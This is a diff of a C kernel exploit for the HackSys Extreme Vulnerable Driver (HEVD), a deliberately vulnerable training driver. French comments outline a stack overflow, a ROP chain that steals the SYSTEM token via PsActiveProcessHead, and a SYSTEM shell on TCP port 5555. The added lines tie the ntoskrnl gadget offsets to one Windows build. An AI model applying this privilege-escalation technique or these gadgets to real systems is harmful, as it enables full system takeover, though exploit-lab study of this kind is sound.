@@ -1,4 +1,4 @@
-// HEVD Stack Buffer Overflow Non-GS
+// HEVD Stack Buffer Overflow Non-GS semi dynamique 
 // Simple Rerverse shell  : ROP chain → token stealing via PsActiveProcessHead 
 //   + KTHREAD.ApcState.Process → retour user via swapgs; iretq ensuite listing 5555 tcp → acces shell system
 
@@ -13,7 +13,14 @@
 #define rop_OFFSET_rip 0x818
 #define BUFF_taille    0xC00
 
-// Gadgets (offsets depuis base ntoskrnl) 
+// Gadgets (offsets depuis base ntoskrnl) par contre ce sont les gadgets adapter que aux context suivant :
+
+// ProductName    DisplayVersion CurrentBuild  UBR
+//___________________________________________________
+//Windows 10~11 Pro 25H2           26200        8037
+
+// a la moindre mise a jour = programme non fonctonelle donc il crashera 
+
 #define OFFSET_POP_RCX           0x257e2a   // pop rcx depile 8 octet
 #define OFFSET_POP_RAX           0x20c2e0   // pop rax depile 8 octet
 #define OFFSET_MOV_RAX_RCX       0x46a5bc   // mov rax, [rcx]
